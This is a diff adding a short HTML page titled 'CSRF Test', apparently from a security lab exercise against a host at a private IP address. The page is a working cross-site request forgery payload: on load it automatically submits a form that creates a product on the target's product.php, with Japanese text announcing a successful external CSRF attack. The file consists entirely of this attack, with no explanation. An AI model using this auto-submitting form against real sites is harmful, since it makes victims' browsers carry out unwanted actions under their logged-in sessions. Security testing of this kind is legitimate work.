@@ -1,0 +1,14 @@
+<html>
+<head><title>CSRF Test</title></head>
+<body onload="document.forms[0].submit();">
+    <h3>ロード中...</h3>
+    
+    <form action="http://192.168.147.128/product.php?mode=make&id=new" 
+          method="POST" 
+          enctype="multipart/form-data"> <input type="text" name="title" value="外部サイトからのCSRF攻撃 (成功版)">
+        <input type="text" name="price" value="999">
+        <input type="hidden" name="type" value="0"> <input type="text" name="text" value="外部CSRF HTMLから送信成功"> <input type="hidden" name="form_state" value="commit">
+    </form>
+
+</body>
+</html>
